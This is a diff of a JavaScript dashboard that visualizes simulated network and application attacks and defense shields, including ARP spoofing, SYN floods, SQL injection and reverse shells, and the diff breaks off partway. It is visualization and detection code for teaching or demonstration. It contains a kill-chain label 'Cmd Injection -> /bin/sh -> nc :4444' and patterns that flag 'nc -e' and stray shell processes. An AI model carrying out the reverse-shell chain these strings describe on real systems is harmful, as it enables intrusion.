@@ -12,7 +12,6 @@ const PRIMARY_RULE_IDS = new Set(['L1-SYN-001', 'L2-FD-001', 'L7-SQLI-001']);
 const BACKUP_RULE_IDS = new Set(['L1-ARP-001', 'L1-SSH-001', 'L7-DOS-001']);
 const VISIBLE_RULE_IDS = new Set([...PRIMARY_RULE_IDS, ...BACKUP_RULE_IDS]);
 const HIDDEN_ATTACK_TAGS = new Set([
-  'RST_INJECTION',
   'PATH_TRAVERSAL',
   'COMMAND_INJECTION',
   'REVERSE_SHELL',
@@ -20,7 +19,6 @@ const HIDDEN_ATTACK_TAGS = new Set([
   'DATA_EXFILTRATION',
   'FORK_BOMB',
 ]);
-const HIDDEN_SCENARIOS = new Set(['S4', 'S6']);
 const DEMO_RULE_ORDER = [
   'L1-SYN-001',
   'L2-FD-001',
@@ -48,16 +46,12 @@ function isVisibleAttackTag(tag) {
 }
 
 function isVisibleAttackEvent(event) {
-  if (!event || !event.scenario) return false;
-  return !HIDDEN_SCENARIOS.has(String(event.scenario).toUpperCase());
+  return Boolean(event && event.scenario);
 }
 
 function isVisiblePacket(pkt) {
   if (!pkt) return false;
   if (pkt.matched_rule_id && !isVisibleRuleId(pkt.matched_rule_id)) return false;
-  const scenario = pkt.metadata && pkt.metadata.scenario;
-  if (scenario && HIDDEN_SCENARIOS.has(String(scenario).toUpperCase())) return false;
-  if (pkt.http_method && HIDDEN_SCENARIOS.has(String(pkt.http_method).toUpperCase())) return false;
   return true;
 }
 
@@ -95,9 +89,9 @@ const state = {
   rttLatency: null,
   rttInterval: null,
   warningTimer: null,
-  rstBannerTimer: null,
   blocklistFeedbackTimer: null,
   synPeak: 0,
+  synPpsPeak: 0,
   nodes: {
     client: '--.--.--.--',
     target: '--.--.--.--',
@@ -143,15 +137,11 @@ const state = {
     mitm_active: false,
     arp_table: [],
     sniffed_packets: [],
-    rst_injection: {
-      active: false,
-      disrupted_sessions: 0,
-      last_rst_at: null,
-      last_seq_num: null,
-      victim_ip: '--.--.--.--',
-      target_ip: '--.--.--.--',
-    },
     syn_history: Array(16).fill(0),
+    syn_pps: 0,
+    syn_pps_history: Array(16).fill(0),
+    syn_dropped_pps: 0,
+    syn_dropped_total: 0,
   },
   osL7State: {
     pstree: [
@@ -213,7 +203,7 @@ const state = {
       { stage: 2, code: 'L7_AUTH_BYPASS', state: 'IDLE', blocked_by: null, summary: '1 req/s L1 Bypass & SQLi Admin Auth' },
       { stage: 3, code: 'OS_REVERSE_SHELL', state: 'IDLE', blocked_by: null, summary: 'Cmd Injection -> /bin/sh -> nc :4444' },
       { stage: 4, code: 'DATA_EXFILTRATION', state: 'IDLE', blocked_by: null, summary: 'Path Traversal /etc/passwd & R&D Flag' },
-      { stage: 5, code: 'SYN_FD_IMPACT', state: 'IDLE', blocked_by: null, summary: 'SYN_RECV Flood, lsof EMFILE & TCP RST' },
+      { stage: 5, code: 'SYN_FD_IMPACT', state: 'IDLE', blocked_by: null, summary: 'SYN_RECV Flood & lsof EMFILE' },
     ],
   },
   // F3-T1: Auto-Mitigation & Active IP Blocklist State
@@ -396,7 +386,7 @@ function initSocket() {
     enqueueTelemetryUpdate(payload);
   });
 
-  // Nhận cập nhật trạng thái mạng L2/L4 trực tiếp (ARP, MitM, SYN, RST)
+  // Nhận cập nhật trạng thái mạng L2/L4 trực tiếp (ARP, MitM, SYN)
   state.socket.on('NETWORK_STATE_UPDATE', (payload) => {
     if (payload.metrics) state.perf.pendingMetrics = payload.metrics;
     if (payload.network_state) state.perf.pendingNetworkState = payload.network_state;
@@ -426,7 +416,6 @@ function initSocket() {
   });
 
   state.socket.on('ATTACK_EVENT', (event) => {
-    // Ẩn hoàn toàn các kịch bản dư thừa (S4, S6) khỏi giao diện FE
     if (!isVisibleAttackEvent(event)) return;
     if (!state.attackEvents.some(item => item.event_id === event.event_id)) state.attackEvents.push(event);
     state.attackEvents = state.attackEvents.slice(-300);
@@ -473,6 +462,7 @@ function initSocket() {
     state.logs = [];
     state.attackEvents = [];
     state.synPeak = 0;
+    state.synPpsPeak = 0;
     state.bruteForceCounter = 0;
     state.perf.incomingLogQueue = [];
     state.perf.pendingMetrics = null;
@@ -492,10 +482,6 @@ function initSocket() {
     if (state.warningTimer) {
       clearTimeout(state.warningTimer);
       state.warningTimer = null;
-    }
-    if (state.rstBannerTimer) {
-      clearTimeout(state.rstBannerTimer);
-      state.rstBannerTimer = null;
     }
     const warnBanner = document.getElementById('warning-banner');
     if (warnBanner) warnBanner.classList.add('hidden');
@@ -784,6 +770,7 @@ function updateDefenseUI(isL3Active, defenseLayers, currentState) {
   const l1Badge = document.getElementById('shield-l1-badge');
 
   if (state.defenseL1Active) {
+    purgeMitmParticles();
     if (l1Pill) { l1Pill.textContent = 'ACTIVE'; l1Pill.className = 'pill-active'; }
     if (l1Btn) l1Btn.classList.add('active');
     if (l1BtnText) l1BtnText.textContent = 'DISABLE L1';
@@ -808,6 +795,7 @@ function updateDefenseUI(isL3Active, defenseLayers, currentState) {
   const l2Badge = document.getElementById('shield-l2-badge');
 
   if (state.defenseL2Active) {
+    purgeReverseShellParticles();
     if (l2Pill) { l2Pill.textContent = 'ACTIVE'; l2Pill.className = 'pill-active'; }
     if (l2Btn) l2Btn.classList.add('active');
     if (l2BtnText) l2BtnText.textContent = 'DISABLE L2';
@@ -945,7 +933,7 @@ function updateMetricsUI(metrics) {
 }
 
 // ==========================================
-// 3B. W3-T1: L2/L4 NETWORK ATTACK VISUALIZATION (ARP, MITM, SYN CHART, RST)
+// 3B. W3-T1: L2/L4 NETWORK ATTACK VISUALIZATION (ARP, MITM, SYN CHART)
 // ==========================================
 function updateNetworkStateUI(netState, metrics) {
   if (!netState) return;
@@ -958,11 +946,12 @@ function updateNetworkStateUI(netState, metrics) {
   const hackerNode = document.getElementById('node-hacker');
   const hackerStatus = document.getElementById('hacker-status');
 
-  if (state.networkState.mitm_active) {
+  if (state.networkState.mitm_active && !state.defenseL1Active) {
     mitmBadge.classList.remove('hidden');
     hackerNode.classList.add('mitm-active');
     hackerStatus.textContent = '⚠️ MITM INTERCEPTING';
   } else {
+    purgeMitmParticles();
     mitmBadge.classList.add('hidden');
     hackerNode.classList.remove('mitm-active');
     hackerStatus.textContent = 'STANDBY';
@@ -970,7 +959,6 @@ function updateNetworkStateUI(netState, metrics) {
 
   renderArpCacheTable(state.networkState.arp_table, state.networkState.mitm_active);
   renderMitmSnifferWindow(state.networkState.sniffed_packets, state.networkState.mitm_active);
-  renderRstMonitor(state.networkState.rst_injection);
   const currentSyn = metrics && typeof metrics.syn_recv === 'number'
     ? metrics.syn_recv
     : (state.networkState.syn_history[state.networkState.syn_history.length - 1] || 0);
@@ -983,17 +971,27 @@ function renderArpCacheTable(arpTable, mitmActive) {
   const card = document.getElementById('arp-cache-card');
   const badge = document.getElementById('arp-status-badge');
   const alertBox = document.getElementById('arp-poison-alert');
-  const spoofedMacEl = document.getElementById('spoofed-mac-value');
+  const detailEl = document.getElementById('arp-poison-detail');
   if (!tbody) return;
 
-  const hasSpoof = Boolean(mitmActive || (Array.isArray(arpTable) && arpTable.some((e) => e.spoofed)));
+  const spoofedEntries = Array.isArray(arpTable) ? arpTable.filter((e) => Boolean(e && e.spoofed)) : [];
+  const hasSpoof = Boolean(mitmActive || spoofedEntries.length > 0);
   if (hasSpoof) {
     card.classList.add('card-alert-red');
     badge.className = 'badge badge-attack';
     badge.textContent = '⚠️ MAC SPOOFED';
     alertBox.classList.remove('hidden');
-    const spoofedEntry = (arpTable || []).find((e) => e.spoofed);
-    if (spoofedEntry && spoofedMacEl) spoofedMacEl.textContent = spoofedEntry.mac;
+    if (detailEl) {
+      const first = spoofedEntries[0];
+      if (first) {
+        const expectedPart = first.expected_mac && first.expected_mac !== first.mac
+          ? ` (thực tế phải là <code>${escapeHtml(first.expected_mac)}</code>)`
+          : '';
+        detailEl.innerHTML = `IP <code>${escapeHtml(first.ip || 'unknown')}</code> (${escapeHtml(first.role || 'NODE')}) bị ánh xạ sai sang MAC <code id="spoofed-mac-value">${escapeHtml(first.mac || 'unknown')}</code>${expectedPart}.`;
+      } else {
+        detailEl.innerHTML = 'Phát hiện trạng thái MitM ARP Spoofing đang hoạt động trên mạng LAN.';
+      }
+    }
   } else {
     card.classList.remove('card-alert-red');
     badge.className = 'badge badge-normal';
@@ -1072,27 +1070,58 @@ function renderMitmSnifferWindow(packets, mitmActive) {
 
 function renderSynBarChart(history, currentVal) {
   const chartEl = document.getElementById('syn-bar-chart');
+  const ppsEl = document.getElementById('syn-pps-current');
   const currentEl = document.getElementById('syn-chart-current');
   const peakEl = document.getElementById('syn-chart-peak');
   const badgeEl = document.getElementById('syn-backlog-badge');
   const cardEl = document.getElementById('syn-rst-card');
+  const hintEl = document.getElementById('syn-metric-source-hint');
   if (!chartEl) return;
 
-  const series = Array.isArray(history) && history.length > 0 ? history : Array(16).fill(0);
-  const latest = typeof currentVal === 'number' ? currentVal : (series[series.length - 1] || 0);
-  const peakVal = Math.max(state.synPeak, latest, ...series.map((v) => (typeof v === 'number' ? v : 0)));
-  state.synPeak = peakVal;
+  const recvSeries = Array.isArray(history) && history.length > 0 ? history : Array(16).fill(0);
+  const ppsSeries =
+    Array.isArray(state.networkState.syn_pps_history) && state.networkState.syn_pps_history.length > 0
+      ? state.networkState.syn_pps_history
+      : Array(16).fill(0);
+  const latestRecv = typeof currentVal === 'number' ? currentVal : (recvSeries[recvSeries.length - 1] || 0);
+  const latestPps = typeof state.networkState.syn_pps === 'number'
+    ? state.networkState.syn_pps
+    : (ppsSeries[ppsSeries.length - 1] || 0);
+  const droppedTotal = typeof state.networkState.syn_dropped_total === 'number'
+    ? state.networkState.syn_dropped_total
+    : 0;
 
-  if (currentEl) currentEl.textContent = String(latest);
-  if (peakEl) peakEl.textContent = String(peakVal);
+  const peakRecv = Math.max(state.synPeak, latestRecv, ...recvSeries.map((v) => (typeof v === 'number' ? v : 0)));
+  const peakPps = Math.max(state.synPpsPeak, latestPps, ...ppsSeries.map((v) => (typeof v === 'number' ? v : 0)));
+  state.synPeak = peakRecv;
+  state.synPpsPeak = peakPps;
 
-  if (latest >= 80) {
+  // Ưu tiên vẽ chuỗi tốc độ SYN/s thật từ PCAP khi có lưu lượng bắt được; nếu không thì vẽ SYN_RECV thật từ kernel
+  const usePpsMode = latestPps > 0 || ppsSeries.some((v) => v > 0) || !(latestRecv > 0 || recvSeries.some((v) => v > 0));
+  const series = usePpsMode ? ppsSeries : recvSeries;
+  const latest = usePpsMode ? latestPps : latestRecv;
+  const peakVal = usePpsMode ? peakPps : peakRecv;
+  const warnThreshold = usePpsMode ? 15 : 20;
+  const criticalThreshold = usePpsMode ? 40 : 80;
+
+  if (ppsEl) ppsEl.textContent = String(latestPps);
+  if (currentEl) currentEl.textContent = String(latestRecv);
+  if (peakEl) peakEl.textContent = usePpsMode ? `${peakVal}/s` : String(peakVal);
+
+  if (hintEl) {
+    const droppedSummary = droppedTotal > 0 ? ` · Đã chặn: <code>${droppedTotal} SYN</code>` : '';
+    hintEl.innerHTML = usePpsMode
+      ? `Biểu đồ: <code>PCAP SYN/s</code> (đo thật từng giây)${droppedSummary} · Ngưỡng: <code>&gt;= 20 SYN/5s</code>`
+      : `Biểu đồ: <code>SYN_RECV</code> (<code>/proc/net/tcp</code>)${droppedSummary} · Ngưỡng: <code>&gt;= 20</code>`;
+  }
+
+  if (latest >= criticalThreshold) {
     badgeEl.className = 'badge badge-attack';
-    badgeEl.textContent = '🔥 BACKLOG: FLOODED';
+    badgeEl.textContent = usePpsMode ? `🔥 SYN FLOOD: ${latest}/s` : '🔥 BACKLOG: FLOODED';
     cardEl.classList.add('card-alert-red');
-  } else if (latest >= 35) {
+  } else if (latest >= warnThreshold) {
     badgeEl.className = 'badge badge-mitm';
-    badgeEl.textContent = '⚠️ BACKLOG: ELEVATED';
+    badgeEl.textContent = usePpsMode ? `⚠️ SYN RATE: ${latest}/s` : '⚠️ BACKLOG: ELEVATED';
     cardEl.classList.remove('card-alert-red');
   } else {
     badgeEl.className = 'badge badge-normal';
@@ -1101,15 +1130,15 @@ function renderSynBarChart(history, currentVal) {
   }
 
   chartEl.innerHTML = '';
-  const maxScale = 250;
+  const maxScale = usePpsMode ? Math.max(100, peakVal) : Math.max(250, peakVal);
   for (const val of series) {
     const col = document.createElement('div');
     col.className = 'syn-bar-col';
 
     const pct = Math.min(100, Math.max(4, Math.round((val / maxScale) * 100)));
     let colorClass = '';
-    if (val >= 80) colorClass = 'syn-critical';
-    else if (val >= 35) colorClass = 'syn-warn';
+    if (val >= criticalThreshold) colorClass = 'syn-critical';
+    else if (val >= warnThreshold) colorClass = 'syn-warn';
 
     col.innerHTML = `
       <span class="syn-bar-val">${val > 0 ? val : ''}</span>
@@ -1117,12 +1146,6 @@ function renderSynBarChart(history, currentVal) {
     `;
     chartEl.appendChild(col);
   }
-}
-
-function renderRstMonitor(rst) {
-  // Đã ẩn TCP RST (S6) khỏi FE theo phạm vi Demo chốt 3 Chính + 3 Backup
-  const box = document.getElementById('rst-status-box');
-  if (!rst || !box) return;
 }
 
 // ==========================================
@@ -1140,11 +1163,19 @@ function updateOsL7StateUI(osState) {
   const serverNode = document.getElementById('node-server');
   const serverStatus = document.getElementById('server-status');
 
-  if (revShell.active) {
+  if (revShell.active && !state.defenseL2Active) {
+    const isSshChain =
+      revShell.kind === 'ssh_chain' ||
+      (typeof revShell.shell_cmd === 'string' && revShell.shell_cmd.includes('ssh_chain'));
     if (revBadge) revBadge.classList.remove('hidden');
     if (serverNode) serverNode.classList.add('compromised');
-    if (serverStatus) serverStatus.textContent = `🐚 REVERSE SHELL -> ${revShell.hacker_ip || state.nodes.attacker}:${revShell.hacker_port || 4444}`;
+    if (serverStatus) {
+      serverStatus.textContent = isSshChain
+        ? `🔐 SSH CHAIN -> ${revShell.hacker_ip || state.nodes.attacker}:${revShell.hacker_port || 22}`
+        : `🐚 REVERSE SHELL -> ${revShell.hacker_ip || state.nodes.attacker}:${revShell.hacker_port || 4444}`;
+    }
   } else {
+    purgeReverseShellParticles();
     if (revBadge) revBadge.classList.add('hidden');
     if (serverNode) serverNode.classList.remove('compromised');
     if (serverStatus) serverStatus.textContent = formatTargetOnlineLabel();
@@ -1161,27 +1192,46 @@ function renderProcessTree(pstree, revShell) {
   const statusBadge = document.getElementById('pstree-status-badge');
   const countBadge = document.getElementById('pstree-proc-count-badge');
   const alertBox = document.getElementById('revshell-alert-box');
+  const titleEl = document.getElementById('revshell-alert-title');
   const cmdEl = document.getElementById('revshell-cmd-value');
   if (!container) return;
 
   const nodes = Array.isArray(pstree) ? pstree : [];
   let totalProcs = 0;
   let hasMalicious = Boolean(revShell && revShell.active);
+  let hasSshChildSession = false;
+  const detectedMalProcs = [];
 
-  function buildTreeHtml(list, isRoot = false) {
+  function buildTreeHtml(list, isRoot = false, parentName = '') {
     const ulClass = isRoot ? 'pstree-root' : 'pstree-branch';
     let html = `<ul class="${ulClass}">`;
     for (const proc of list) {
       totalProcs += 1;
+      const procName = String(proc.name || '');
+      const procCmd = typeof proc.cmd === 'string' ? proc.cmd : procName;
+      const isShellProc =
+        procName === '/bin/sh' ||
+        procName === 'sh' ||
+        procName === 'bash' ||
+        procCmd.includes('/bin/sh');
+      // Shell sinh ra bởi sshd (ví dụ S3 FD Exhaustion dùng SSH exec_command)
+      // hoặc docker-init không tự động bị gắn nhầm là S1 SSH Chain / Reverse Shell nếu revShell.active = false
+      const isBenignSshOrInitShell =
+        isShellProc && !proc.suspicious && (parentName === 'sshd' || parentName === 'docker-init');
+      if (parentName === 'sshd') {
+        hasSshChildSession = true;
+      }
+
       const isMal = Boolean(
         proc.suspicious ||
-          proc.name === '/bin/sh' ||
-          proc.name === 'sh' ||
-          proc.name === 'nc' ||
-          proc.name === 'bash' ||
-          (typeof proc.cmd === 'string' && (proc.cmd.includes('/bin/sh') || proc.cmd.includes('nc -e'))),
+          procName === 'nc' ||
+          procCmd.includes('nc -e') ||
+          (isShellProc && !isBenignSshOrInitShell),
       );
-      if (isMal) hasMalicious = true;
+      if (isMal) {
+        hasMalicious = true;
+        detectedMalProcs.push(`[PID ${proc.pid}] ${procCmd}`);
+      }
 
       const rowClass = isMal ? 'pstree-node-row pstree-node-malicious' : 'pstree-node-row';
       const icon = isMal ? '🚨' : proc.pid === 1 ? '⚙️' : '🔹';
@@ -1190,10 +1240,10 @@ function renderProcessTree(pstree, revShell) {
       html += `<span>${icon}</span>`;
       html += `<span class="pstree-pid">[PID ${escapeHtml(proc.pid)}]</span>`;
       html += `<span class="pstree-user">(${escapeHtml(proc.user || 'node')})</span>`;
-      html += `<code class="pstree-cmd">${escapeHtml(proc.cmd || proc.name)}</code>`;
+      html += `<code class="pstree-cmd">${escapeHtml(procCmd)}</code>`;
       html += `</div>`;
       if (Array.isArray(proc.children) && proc.children.length > 0) {
-        html += buildTreeHtml(proc.children, false);
+        html += buildTreeHtml(proc.children, false, procName);
       }
       html += `</li>`;
     }
@@ -1201,17 +1251,39 @@ function renderProcessTree(pstree, revShell) {
     return html;
   }
 
-  container.innerHTML = buildTreeHtml(nodes, true);
+  container.innerHTML = buildTreeHtml(nodes, true, '');
   if (countBadge) countBadge.textContent = `${totalProcs} procs`;
 
   if (hasMalicious) {
+    const isSshChain = Boolean(
+      revShell &&
+        revShell.active &&
+        (revShell.kind === 'ssh_chain' ||
+          (typeof revShell.shell_cmd === 'string' && revShell.shell_cmd.includes('ssh_chain'))),
+    );
+    const isRevShell = Boolean(revShell && revShell.active && !isSshChain);
+
     card.classList.add('card-alert-red');
     statusBadge.className = 'badge badge-attack';
-    statusBadge.textContent = '🚨 SHELL SPAWNED (/bin/sh)';
-    alertBox.classList.remove('hidden');
-    if (cmdEl && revShell && revShell.shell_cmd) {
-      cmdEl.textContent = revShell.shell_cmd;
+    if (isSshChain) {
+      statusBadge.textContent = '🚨 S1 SSH CHAIN ACTIVE';
+      if (titleEl) titleEl.textContent = 'S1 SSH CHAIN DETECTED!';
+      if (cmdEl) cmdEl.textContent = revShell.shell_cmd || 'ssh_chain -> remote command execution';
+    } else if (isRevShell) {
+      statusBadge.textContent = '🚨 SHELL SPAWNED (/bin/sh)';
+      if (titleEl) titleEl.textContent = 'REVERSE SHELL / COMMAND INJECTION!';
+      if (cmdEl) cmdEl.textContent = revShell.shell_cmd || detectedMalProcs[0] || '/bin/sh';
+    } else {
+      statusBadge.textContent = '🚨 ANOMALOUS PROCESS';
+      if (titleEl) titleEl.textContent = 'ANOMALOUS PROCESS DETECTED!';
+      if (cmdEl) cmdEl.textContent = detectedMalProcs.slice(0, 2).join(' -> ') || 'suspicious child process';
     }
+    alertBox.classList.remove('hidden');
+  } else if (hasSshChildSession) {
+    card.classList.remove('card-alert-red');
+    statusBadge.className = 'badge badge-shield';
+    statusBadge.textContent = 'SSH SESSION ACTIVE';
+    alertBox.classList.add('hidden');
   } else {
     card.classList.remove('card-alert-red');
     statusBadge.className = 'badge badge-normal';
@@ -1309,10 +1381,8 @@ function renderL7AlertsTable(alerts, counters) {
   if (cntSqli) cntSqli.textContent = String(c.sqli_count || 0);
   if (cntHeavyDos) cntHeavyDos.textContent = String(c.heavy_dos_count || 0);
 
-  // Chỉ giữ lại cảnh báo L3 chốt trên FE: SQL_INJECTION (Chính) & HEAVY_DOS (Backup)
-  const list = (Array.isArray(alerts) ? alerts : []).filter(
-    (a) => a && (a.category === 'SQL_INJECTION' || a.category === 'HEAVY_DOS'),
-  );
+  // Hiển thị toàn bộ cảnh báo L7 thực tế nhận từ backend (tránh ẩn nhầm khi có Brute-Force / CMDi / Traversal)
+  const list = (Array.isArray(alerts) ? alerts : []).filter((a) => Boolean(a && a.category));
   if (totalBadge) {
     totalBadge.textContent = `${list.length} alerts`;
     totalBadge.className = list.length > 0 ? 'badge badge-attack' : 'badge badge-normal';
@@ -1365,7 +1435,7 @@ let floatingLabels = [];
 
 // Bán kính va chạm của 3 Lớp Khiên Chắn đồng tâm quanh Target Server (Task W5-T1)
 const SHIELD_RADII = {
-  L1_NETWORK: 152, // Vòng ngoài cùng (Cyan): Static ARP + iptables SYN/RST Filter
+  L1_NETWORK: 152, // Vòng ngoài cùng (Cyan): Static ARP + iptables SYN Filter
   L2_OS: 126,      // Vòng giữa (Amber/Yellow): tcp_syncookies=1 + ulimit/cgroups + nologin
   L3_APP: 98,      // Vòng trong cùng (Green): Prepared SQL + Token Bucket + Input Sanitizer
 };
@@ -1375,7 +1445,7 @@ const SHIELD_RADII = {
  * Trả về null nếu không có lớp khiên tương ứng nào đang bật (gói tin lọt qua phễu và đánh trúng đích!)
  */
 function resolveBlockingShieldLayer(tag) {
-  // 1. Tấn công Mạng L2/L4: ARP Spoofing & TCP RST Injection -> Chặn tại Khiên Mạng L1
+  // 1. Tấn công Mạng L2/L4: ARP Spoofing -> Chặn tại Khiên Mạng L1
   if (tag === 'ARP_SPOOF') {
     if (state.defenseL1Active) {
       return {
@@ -1383,18 +1453,6 @@ function resolveBlockingShieldLayer(tag) {
         radius: SHIELD_RADII.L1_NETWORK,
         color: '#1D4ED8',
         label: '🛡️ BLOCKED [L1: STATIC ARP]',
-      };
-    }
-    return null;
-  }
-
-  if (tag === 'RST_INJECTION') {
-    if (state.defenseL1Active) {
-      return {
-        layer: 'L1',
-        radius: SHIELD_RADII.L1_NETWORK,
-        color: '#1D4ED8',
-        label: '🛡️ DROPPED [L1: IPTABLES RST FILTER]',
       };
     }
     return null;
@@ -1441,14 +1499,6 @@ function resolveBlockingShieldLayer(tag) {
         radius: SHIELD_RADII.L2_OS,
         color: '#1D4ED8',
         label: '🛡️ BLOCKED [L2: NOLOGIN / SSH POLICY]',
-      };
-    }
-    if (state.defenseL1Active) {
-      return {
-        layer: 'L1',
-        radius: SHIELD_RADII.L1_NETWORK,
-        color: '#1D4ED8',
-        label: '🛡️ DROPPED [L1: IPTABLES SSH]',
       };
     }
     return null;
@@ -1672,6 +1722,22 @@ function clearParticles() {
   floatingLabels = [];
 }
 
+function purgeReverseShellParticles() {
+  for (let i = particles.length - 1; i >= 0; i--) {
+    if (particles[i].type === 'REVERSE_SHELL') {
+      particles.splice(i, 1);
+    }
+  }
+}
+
+function purgeMitmParticles() {
+  for (let i = particles.length - 1; i >= 0; i--) {
+    if (particles[i].mitmRelay) {
+      particles.splice(i, 1);
+    }
+  }
+}
+
 /**
  * Tạo hạt di chuyển dựa trên bản tin Telemetry
  */
@@ -1742,15 +1808,17 @@ function spawnPacketParticles(log) {
 
   if (!isVisibleAttackTag(log.attack_tag)) return;
 
-  if (log.attack_tag === 'RST_INJECTION') {
-    return;
-  }
-
   if (log.attack_tag === 'COMMAND_INJECTION' || log.attack_tag === 'REVERSE_SHELL') {
     const l3SanitizerOn = Boolean(
       state.defenseL3Active || (typeof state.defenseL3Active === 'boolean' && state.defenseL3Subflags.input_sanitization),
     );
-    const isBlockedByL3 = Boolean(l3SanitizerOn && log.status_code >= 400 && log.attack_tag !== 'REVERSE_SHELL');
+    const isBlockedByL3 = Boolean(
+      log.attack_tag !== 'REVERSE_SHELL' &&
+        (l3SanitizerOn ||
+          log.defense_action === 'blocked' ||
+          log.defense_action === 'sanitized' ||
+          (typeof log.status_code === 'number' && log.status_code >= 400)),
+    );
     const isBlockedByL2 = Boolean(state.defenseL2Active);
     // 1. Hacker gửi payload Command Injection lên Server
     for (let i = 0; i < 8; i++) {
@@ -1821,7 +1889,7 @@ function spawnPacketParticles(log) {
   } else {
     // Lưu lượng Client bình thường:
     // Nếu đang bị ARP Spoofing (MitM), gói tin bị bẻ góc đi vòng qua Node Hacker (Client -> Hacker -> Server)
-    if (state.networkState.mitm_active) {
+    if (state.networkState.mitm_active && !state.defenseL1Active) {
       spawnMitmBentParticles(clientPos, hackerPos, serverPos);
     } else {
       // Đường truyền thẳng bình thường Client -> Server (Chấm tròn xanh ngọc #10B981)
@@ -1852,6 +1920,7 @@ function spawnPacketParticles(log) {
  * Chặng 2: Hacker -> Target Server (đổi sang màu cam #D97706 báo hiệu đã bị Sniff!)
  */
 function spawnMitmBentParticles(clientPos, hackerPos, serverPos) {
+  if (state.defenseL1Active) return;
   for (let i = 0; i < 5; i++) {
     particles.push({
       x: clientPos.x,
@@ -1879,6 +1948,7 @@ function spawnMitmBentParticles(clientPos, hackerPos, serverPos) {
  * W4-T1: Tạo luồng hạt Reverse Shell đi NGƯỢC từ Target Server (.20) về Hacker (.66)
  */
 function spawnReverseShellOutboundParticles(serverPos, hackerPos, count = 6) {
+  if (state.defenseL2Active) return;
   for (let i = 0; i < count; i++) {
     particles.push({
       x: serverPos.x,
@@ -1900,7 +1970,9 @@ function spawnReverseShellOutboundParticles(serverPos, hackerPos, count = 6) {
 
 function startReverseShellBeaconLoop() {
   setInterval(() => {
+    if (state.defenseL2Active) return;
     if (!state.osL7State || !state.osL7State.reverse_shell || !state.osL7State.reverse_shell.active) return;
+    if (document.hidden || !canvas || canvas.width === 0 || canvas.height === 0) return;
     const serverNode = document.getElementById('node-server');
     const hackerNode = document.getElementById('node-hacker');
     const wrapper = document.getElementById('canvas-wrapper');
@@ -2023,7 +2095,7 @@ function drawNetworkLinks() {
   const hX = layout.hackerPos.x;
   const hY = layout.hackerPos.y;
 
-  if (state.networkState.mitm_active) {
+  if (state.networkState.mitm_active && !state.defenseL1Active) {
     // Đường thẳng Client -> Server bị vô hiệu hóa khi bị ARP Spoofing
     drawDirectionalLane(cX, cY, sX, sY, '#CBD5E1', [4, 6], 1.5);
 
@@ -2103,7 +2175,7 @@ function drawNetworkLinks() {
   }
 
   // W4-T1: Vẽ đường kết nối Reverse Shell NGƯỢC từ Target Server (.20) về Hacker (.66)
-  if (state.osL7State && state.osL7State.reverse_shell && state.osL7State.reverse_shell.active) {
+  if (!state.defenseL2Active && state.osL7State && state.osL7State.reverse_shell && state.osL7State.reverse_shell.active) {
     ctx.save();
     ctx.beginPath();
     ctx.strokeStyle = '#DC2626';
@@ -2178,7 +2250,7 @@ function updateAndDrawParticles() {
     }
 
     // W5-T1: KIỂM TRA VA CHẠM TẠI ĐÚNG LỚP KHIÊN CHẮN TƯƠNG ỨNG (L1 OUTER 152px / L2 MIDDLE 126px / L3 INNER 98px)
-    const isMaliciousParticle = p.type === 'ATTACK' || p.type === 'ARP_SPOOF' || p.type === 'RST_INJECTION';
+    const isMaliciousParticle = p.type === 'ATTACK' || p.type === 'ARP_SPOOF';
     if (isMaliciousParticle) {
       const shieldMatch = resolveBlockingShieldLayer(p.tag);
       const distToTarget = Math.hypot(p.targetX - p.x, p.targetY - p.y);
@@ -2193,10 +2265,27 @@ function updateAndDrawParticles() {
       }
     }
 
+    if (p.type === 'REVERSE_SHELL' && state.defenseL2Active) {
+      const shieldMatch = resolveBlockingShieldLayer('REVERSE_SHELL');
+      const distFromServer = Math.hypot(p.x - p.startX, p.y - p.startY);
+      if (shieldMatch && (distFromServer >= shieldMatch.radius || p.progress >= 0.95)) {
+        spawnShieldDeflection(p.x, p.y, shieldMatch.color, shieldMatch.label, {
+          x: p.startX,
+          y: p.startY,
+        });
+        particles.splice(i, 1);
+        continue;
+      }
+    }
+
     // Đã chạm đích của chặng hiện tại
     if (p.progress >= 1) {
       // Nếu là gói tin MitM vừa tới Node Hacker (chặng 1) -> Bẻ góc chuyển tiếp sang Server (chặng 2)
       if (p.mitmRelay && p.leg === 1) {
+        if (state.defenseL1Active || !state.networkState.mitm_active) {
+          particles.splice(i, 1);
+          continue;
+        }
         p.leg = 2;
         p.progress = 0;
         p.startX = p.targetX;
@@ -2289,7 +2378,12 @@ function triggerServerCompromisedVisual() {
   const server = document.getElementById('node-server');
   server.classList.add('compromised');
   setTimeout(() => {
-    const revActive = Boolean(state.osL7State && state.osL7State.reverse_shell && state.osL7State.reverse_shell.active);
+    const revActive = Boolean(
+      !state.defenseL2Active &&
+        state.osL7State &&
+        state.osL7State.reverse_shell &&
+        state.osL7State.reverse_shell.active,
+    );
     if (!revActive) {
       server.classList.remove('compromised');
     }
@@ -2832,7 +2926,7 @@ function attackEventToTelemetryLog(event) {
   const isIpBlocked = Array.isArray(state.autoMitigation?.active_blocklist) &&
     state.autoMitigation.active_blocklist.some((b) => b.ip === srcIp);
   const shieldActive =
-    (event.scenario === 'S1' && Boolean(state.defenseL1Active || state.defenseL2Active)) ||
+    (event.scenario === 'S1' && Boolean(state.defenseL2Active)) ||
     (event.scenario === 'S2' && Boolean(state.defenseL1Active || state.defenseL2Active)) ||
     (event.scenario === 'S3' && Boolean(state.defenseL2Active)) ||
     (event.scenario === 'S5' && Boolean(state.defenseL1Active));
@@ -2957,14 +3051,19 @@ function updateKillChainUI(kcState) {
       }
     } else if (Array.isArray(state.killChain.stages)) {
       // Fallback theo killChain backend nếu chưa có rule hit trực tiếp
-      const matchedKc = state.killChain.stages.find(
-        (s) =>
-          cfg.kcStages.includes(s.stage) &&
-          s.state !== 'IDLE' &&
-          // Không để stage 5 bị nhầm giữa L1 SYN và L2 FD khi chỉ 1 lớp bị tác động
-          !(s.stage === 5 && cfg.id === 'l2' && s.blocked_by === 'L1_NETWORK_SHIELD') &&
-          !(s.stage === 5 && cfg.id === 'l1' && s.blocked_by === 'L2_OS_KERNEL_SHIELD'),
-      );
+      const matchedKc = state.killChain.stages.find((s) => {
+        if (!cfg.kcStages.includes(s.stage) || s.state === 'IDLE') return false;
+        // Không để stage 5 bị nhầm giữa L1 (SYN) và L2 (FD_EXHAUSTION), kể cả khi chưa bật khiên (blocked_by = null)
+        if (s.stage === 5) {
+          if (cfg.id === 'l2' && (s.blocked_by === 'L1_NETWORK_SHIELD' || s.last_tag === 'SYN_FLOOD')) {
+            return false;
+          }
